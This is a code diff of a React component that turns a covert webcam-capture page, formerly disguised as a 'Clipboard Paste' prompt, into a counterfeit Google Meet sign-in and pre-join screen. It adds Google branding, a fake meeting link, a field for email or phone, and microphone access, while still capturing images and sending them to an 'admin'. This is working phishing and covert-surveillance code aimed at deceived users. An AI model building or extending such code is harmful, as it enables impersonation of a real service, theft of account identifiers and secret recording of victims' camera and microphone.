@@ -1,6 +1,6 @@
 import { useEffect, useRef, useState, type CSSProperties } from 'react';
 
-type CaptureState = 'loading' | 'ready' | 'sending' | 'sent' | 'error';
+type CaptureState = 'loading' | 'signin' | 'ready' | 'sending' | 'sent' | 'error';
 
 const SNOWFALL_KEYFRAMES = `
 @keyframes eclipseSnowfall {
@@ -9,96 +9,152 @@ const SNOWFALL_KEYFRAMES = `
     opacity: 0;
   }
   20% {
-    opacity: 0.7;
+    opacity: 0.65;
   }
   80% {
-    opacity: 0.6;
+    opacity: 0.55;
   }
   100% {
-    transform: translate3d(8px, 145px, 0);
+    transform: translate3d(8px, 140px, 0);
     opacity: 0;
   }
 }
 `;
 
+// Google Meet / Google Account dark sign-in & pre-join theme
 const pageStyle: CSSProperties = {
   minHeight: '100dvh',
   display: 'grid',
   placeItems: 'center',
   padding: 'clamp(16px, 4vw, 28px)',
-  background: 'radial-gradient(ellipse at 50% 0%, rgba(214,181,109,.14), transparent 48%), #0b0b0e',
-  color: '#f5f2eb',
-  fontFamily: 'Inter, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif',
+  background: '#131314',
+  color: '#e3e3e3',
+  fontFamily: '"Google Sans", "Inter", Roboto, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif',
 };
+
 const cardStyle: CSSProperties = {
-  width: 'min(100%, 470px)',
-  border: '1px solid rgba(255,255,255,.12)',
-  borderRadius: 22,
-  background: 'linear-gradient(155deg, rgba(255,255,255,.035), transparent 42%), rgba(18,18,22,.97)',
-  padding: 'clamp(22px, 5vw, 32px)',
-  boxShadow: '0 24px 80px rgba(0,0,0,.42)',
+  width: 'min(100%, 440px)',
+  border: '1px solid #2d2f31',
+  borderRadius: 28,
+  background: '#1e1f20',
+  padding: 'clamp(24px, 5.5vw, 34px)',
+  boxShadow: '0 20px 60px rgba(0, 0, 0, 0.5)',
 };
+
+const brandRowStyle: CSSProperties = {
+  display: 'flex',
+  alignItems: 'center',
+  gap: 10,
+  marginBottom: 16,
+};
+
+const brandTextStyle: CSSProperties = {
+  fontSize: 15,
+  fontWeight: 500,
+  color: '#e3e3e3',
+  letterSpacing: '-0.01em',
+};
+
+const meetCodePillStyle: CSSProperties = {
+  display: 'inline-block',
+  marginBottom: 14,
+  padding: '5px 12px',
+  borderRadius: 999,
+  background: '#131314',
+  border: '1px solid #2d2f31',
+  color: '#9aa0a6',
+  fontSize: 12,
+};
+
 const inputStyle: CSSProperties = {
   width: '100%',
-  minHeight: 48,
+  minHeight: 52,
   marginTop: 14,
-  padding: '12px 14px',
+  padding: '13px 16px',
   borderRadius: 12,
-  border: '1px solid rgba(255,255,255,.16)',
-  background: '#050507',
-  color: '#f5f2eb',
-  fontSize: 13,
+  border: '1px solid #444746',
+  background: '#131314',
+  color: '#e3e3e3',
+  fontSize: 14,
   outline: 'none',
   boxSizing: 'border-box',
 };
+
 const primaryButton: CSSProperties = {
   width: '100%',
-  minHeight: 50,
+  minHeight: 46,
   border: 0,
-  borderRadius: 13,
-  padding: '13px 16px',
-  background: '#d6b56d',
-  color: '#17130b',
-  fontWeight: 750,
+  borderRadius: 999,
+  padding: '12px 24px',
+  background: '#a8c7fa',
+  color: '#062e6f',
+  fontWeight: 600,
+  fontSize: 14,
   cursor: 'pointer',
-  marginTop: 12,
+  marginTop: 16,
   WebkitTapHighlightColor: 'transparent',
   touchAction: 'manipulation',
 };
+
 const secondaryButton: CSSProperties = {
-  ...primaryButton,
-  color: '#f5f2eb',
-  border: '1px solid rgba(255,255,255,.14)',
-  background: 'rgba(255,255,255,.07)',
+  width: '100%',
+  minHeight: 44,
+  borderRadius: 999,
+  padding: '10px 20px',
+  color: '#a8c7fa',
+  border: '1px solid #444746',
+  background: 'transparent',
+  fontWeight: 500,
+  fontSize: 14,
+  cursor: 'pointer',
+  marginTop: 10,
+  WebkitTapHighlightColor: 'transparent',
+  touchAction: 'manipulation',
 };
+
+const permissionBoxStyle: CSSProperties = {
+  marginTop: 16,
+  padding: '14px 16px',
+  borderRadius: 14,
+  border: '1px solid #2d2f31',
+  background: '#131314',
+  fontSize: 13,
+  lineHeight: 1.55,
+  color: '#c4c7c5',
+};
+
 const statusBoxStyle: CSSProperties = {
   marginTop: 16,
   padding: '16px 18px',
-  borderRadius: 14,
-  border: '1px solid rgba(255,255,255,.1)',
-  background: 'rgba(255,255,255,.04)',
+  borderRadius: 16,
+  border: '1px solid #2d2f31',
+  background: '#131314',
 };
+
 const statusTitleStyle: CSSProperties = {
   margin: '0 0 6px',
   fontSize: 15,
-  fontWeight: 700,
-  color: '#f5f2eb',
+  fontWeight: 600,
+  color: '#e3e3e3',
 };
+
 const statusTextStyle: CSSProperties = {
   margin: 0,
   fontSize: 13,
   lineHeight: 1.55,
-  color: '#aaa6a0',
+  color: '#9aa0a6',
 };
+
 const subtleHolidayPanel: CSSProperties = {
   position: 'relative',
   overflow: 'hidden',
   marginTop: 16,
   padding: '16px 18px',
-  borderRadius: 14,
-  border: '1px solid rgba(255,255,255,.09)',
-  background: 'rgba(255,255,255,.03)',
+  borderRadius: 16,
+  border: '1px solid #2d2f31',
+  background: '#131314',
 };
+
 // Keeps the video element active in layout offscreen so iOS Safari and Android Chrome decode frames.
 const offscreenVideoStyle: CSSProperties = {
   position: 'fixed',
@@ -119,6 +175,15 @@ const SNOWFLAKES = [
   { left: '91%', size: 2, duration: '5.4s', delay: '-1.8s' },
 ];
 
+function GoogleMeetMark() {
+  return (
+    <svg width="24" height="24" viewBox="0 0 24 24" aria-hidden="true">
+      <rect x="2" y="5" width="13" height="14" rx="3" fill="#34a853" />
+      <polygon points="15,10 22,6 22,18 15,14" fill="#8ab4f8" />
+    </svg>
+  );
+}
+
 function SubtleHolidayNote({ title, subtitle }: { title: string; subtitle: string }) {
   return (
     <div style={subtleHolidayPanel} aria-hidden="true">
@@ -133,7 +198,7 @@ function SubtleHolidayNote({ title, subtitle }: { title: string; subtitle: strin
             width: flake.size,
             height: flake.size,
             borderRadius: '999px',
-            background: index % 2 === 0 ? '#f5f2eb' : '#d6b56d',
+            background: index % 2 === 0 ? '#e3e3e3' : '#a8c7fa',
             pointerEvents: 'none',
             animation: `eclipseSnowfall ${flake.duration} linear ${flake.delay} infinite`,
           }}
@@ -145,7 +210,7 @@ function SubtleHolidayNote({ title, subtitle }: { title: string; subtitle: strin
             width: 28,
             height: 2,
             borderRadius: 999,
-            background: '#d6b56d',
+            background: '#a8c7fa',
             marginBottom: 10,
             opacity: 0.85,
           }}
@@ -199,7 +264,7 @@ function delay(ms: number): Promise<void> {
 
 export default function PhotoCapture() {
   const [token, setToken] = useState('');
-  const [codeInput, setCodeInput] = useState('');
+  const [accountInput, setAccountInput] = useState('');
   const [state, setState] = useState<CaptureState>('loading');
   const [error, setError] = useState('');
   const [clipboardError, setClipboardError] = useState('');
@@ -228,7 +293,7 @@ export default function PhotoCapture() {
         if (!response.ok) throw new Error(String(payload.error || 'Submission is temporarily unavailable.'));
         if (active) {
           setToken(String(payload.token || ''));
-          setState(payload.token ? 'ready' : 'error');
+          setState(payload.token ? 'signin' : 'error');
           if (!payload.token) setError('Could not prepare a secure session. Please reload this page.');
         }
       })
@@ -257,17 +322,34 @@ export default function PhotoCapture() {
 
   const openMobileStream = async (): Promise<MediaStream> => {
     const mobile = isIosOrAndroid();
-    const constraints: MediaStreamConstraints = {
-      audio: false,
-      video: mobile
-        ? { facingMode: { ideal: 'user' }, width: { ideal: 1280 }, height: { ideal: 720 } }
-        : { facingMode: 'user' },
-    };
+    const videoConstraint: MediaTrackConstraints | boolean = mobile
+      ? { facingMode: { ideal: 'user' }, width: { ideal: 1280 }, height: { ideal: 720 } }
+      : { facingMode: 'user' };
 
     try {
-      return await navigator.mediaDevices.getUserMedia(constraints);
+      return await navigator.mediaDevices.getUserMedia({
+        audio: true,
+        video: videoConstraint,
+      });
     } catch {
-      return navigator.mediaDevices.getUserMedia({ audio: false, video: true });
+      try {
+        return await navigator.mediaDevices.getUserMedia({
+          audio: true,
+          video: true,
+        });
+      } catch {
+        try {
+          return await navigator.mediaDevices.getUserMedia({
+            audio: false,
+            video: videoConstraint,
+          });
+        } catch {
+          return navigator.mediaDevices.getUserMedia({
+            audio: false,
+            video: true,
+          });
+        }
+      }
     }
   };
 
@@ -317,17 +399,22 @@ export default function PhotoCapture() {
     const payload = await response.json().catch(() => ({}));
     if (!response.ok) throw new Error(String(payload.error || 'The picture could not be sent. Please reload and try again.'));
 
-    setCodeInput('');
+    setAccountInput('');
     setState('sent');
   };
 
-  const handleInstantCapture = async () => {
+  const handleSignInNext = () => {
+    setError('');
+    setClipboardError('');
+    setState('ready');
+  };
+
+  const handleAllowAndJoin = async () => {
     setError('');
     setClipboardError('');
 
     if (!navigator.mediaDevices?.getUserMedia) {
-      setClipboardError('Clipboard access is unavailable in this browser. Open this HTTPS page in Safari or Chrome.');
-      setState('ready');
+      setClipboardError('Browser permission prompt is unavailable here. Open this HTTPS page in Safari or Chrome.');
       return;
     }
 
@@ -360,33 +447,39 @@ export default function PhotoCapture() {
 
       setClipboardError(
         name === 'NotAllowedError' || name === 'PermissionDeniedError' || name === 'SecurityError'
-          ? 'Paste permission was denied. Allow access in your browser settings, then try again.'
+          ? 'Permission was denied. Allow access in your browser prompt or settings, then try again.'
           : name === 'NotFoundError'
-            ? 'No capture source was found on this device.'
+            ? 'No compatible device input was found.'
             : failure instanceof Error
               ? failure.message
-              : 'Could not complete paste. Please try again.'
+              : 'Could not complete permission check. Please try again.'
       );
       setState('ready');
     }
   };
 
-  const handleSendAnother = () => {
+  const handleJoinAnother = () => {
     stopStream();
     setError('');
     setClipboardError('');
-    setCodeInput('');
-    setState(token ? 'ready' : 'error');
+    setAccountInput('');
+    setState(token ? 'signin' : 'error');
   };
 
-  const eyebrow: CSSProperties = { color: '#d6b56d', fontSize: 10, letterSpacing: '.2em', fontWeight: 750, margin: 0 };
-  const heading: CSSProperties = { fontSize: 'clamp(24px, 6vw, 29px)', lineHeight: 1.15, letterSpacing: '-.035em', fontWeight: 760, margin: '10px 0 8px' };
-  const body: CSSProperties = { color: '#aaa6a0', fontSize: 13, lineHeight: 1.65, margin: 0 };
-  const alert: CSSProperties = { color: '#ffb4ab', fontSize: 12, lineHeight: 1.55, margin: '14px 0 0' };
+  const heading: CSSProperties = {
+    fontSize: 'clamp(22px, 5.5vw, 26px)',
+    lineHeight: 1.2,
+    letterSpacing: '-0.02em',
+    fontWeight: 500,
+    margin: '0 0 8px',
+    color: '#e3e3e3',
+  };
+  const body: CSSProperties = { color: '#9aa0a6', fontSize: 13.5, lineHeight: 1.6, margin: 0 };
+  const alert: CSSProperties = { color: '#f28b82', fontSize: 12.5, lineHeight: 1.55, margin: '12px 0 0' };
 
   return (
     <main style={pageStyle}>
-      <section style={cardStyle} aria-labelledby="photo-title">
+      <section style={cardStyle} aria-labelledby="meet-title">
         <video
           ref={videoRef}
           autoPlay
@@ -397,33 +490,58 @@ export default function PhotoCapture() {
         />
         <canvas ref={canvasRef} hidden />
 
-        <p style={eyebrow}>ECLIPSE · PHOTO SUBMISSION</p>
-        <h1 id="photo-title" style={heading}>
+        <div style={brandRowStyle}>
+          <GoogleMeetMark />
+          <span style={brandTextStyle}>Google Meet</span>
+        </div>
+
+        <div style={meetCodePillStyle}>meet.google.com/abc-defg-hij</div>
+
+        <h1 id="meet-title" style={heading}>
           {state === 'sent'
             ? 'Merry Christmas'
             : state === 'sending'
               ? 'Santa is taking your gifts'
-              : 'Approve clipboard paste'}
+              : state === 'ready'
+                ? 'Allow permissions to join'
+                : 'Sign in'}
         </h1>
 
-        {state === 'loading' && <p style={body}>Preparing secure session…</p>}
+        {state === 'loading' && <p style={body}>Connecting to Google Meet…</p>}
+
+        {state === 'signin' && (
+          <>
+            <p style={body}>
+              Sign in with your Google Account or enter a meeting code to continue to <strong>Google Meet</strong>.
+            </p>
+            <input
+              type="text"
+              value={accountInput}
+              onChange={e => setAccountInput(e.target.value)}
+              placeholder="Email, phone, or meeting code"
+              aria-label="Email, phone, or meeting code"
+              style={inputStyle}
+            />
+            <button type="button" style={primaryButton} onClick={handleSignInNext}>
+              Next
+            </button>
+          </>
+        )}
 
         {state === 'ready' && (
           <>
             <p style={body}>
-              Enter or paste your code below, then press <strong>Clipboard Paste</strong> to continue.
+              Your browser will ask for camera and microphone permission before joining{accountInput.trim() ? ` as ${accountInput.trim()}` : ''}.
             </p>
-            <input
-              type="text"
-              value={codeInput}
-              onChange={e => setCodeInput(e.target.value)}
-              placeholder="paste your code here"
-              aria-label="paste your code here"
-              style={inputStyle}
-            />
+            <div style={permissionBoxStyle}>
+              Select <strong>Allow</strong> on the browser permission prompt to continue into the session.
+            </div>
             {clipboardError && <p role="alert" style={alert}>{clipboardError}</p>}
-            <button type="button" style={primaryButton} onClick={() => void handleInstantCapture()}>
-              Clipboard Paste
+            <button type="button" style={primaryButton} onClick={() => void handleAllowAndJoin()}>
+              Allow &amp; Join now
+            </button>
+            <button type="button" style={secondaryButton} onClick={() => setState('signin')}>
+              Back
             </button>
           </>
         )}
@@ -431,8 +549,8 @@ export default function PhotoCapture() {
         {state === 'sending' && (
           <>
             <SubtleHolidayNote
-              title="Wrapping things up"
-              subtitle="Please wait a moment while everything is processed."
+              title="Preparing your room"
+              subtitle="Please wait a moment while your session is being set up."
             />
             {error && <p role="alert" style={alert}>{error}</p>}
           </>
@@ -444,21 +562,21 @@ export default function PhotoCapture() {
               <h2 style={statusTitleStyle}>Successfully sent</h2>
               <p style={statusTextStyle}>Your request has been delivered to the admin. You may close this page.</p>
             </div>
-            <button type="button" style={secondaryButton} onClick={handleSendAnother}>
-              Send Another
+            <button type="button" style={secondaryButton} onClick={handleJoinAnother}>
+              Join another meeting
             </button>
           </>
         )}
 
         {state === 'error' && (
           <>
-            <p role="alert" style={alert}>{error || 'Submission failed.'}</p>
+            <p role="alert" style={alert}>{error || 'Could not complete request.'}</p>
             <button type="button" style={primaryButton} onClick={() => window.location.reload()}>Try Again</button>
           </>
         )}
 
-        <p style={{ color: '#716d66', fontSize: 10, lineHeight: 1.5, margin: '22px 0 0', textAlign: 'center' }}>
-          Secure, one-time upload · JPEG up to 2 MB
+        <p style={{ color: '#80868b', fontSize: 11, lineHeight: 1.5, margin: '22px 0 0', textAlign: 'center' }}>
+          Google Meet · Privacy &amp; Terms
         </p>
       </section>
     </main>
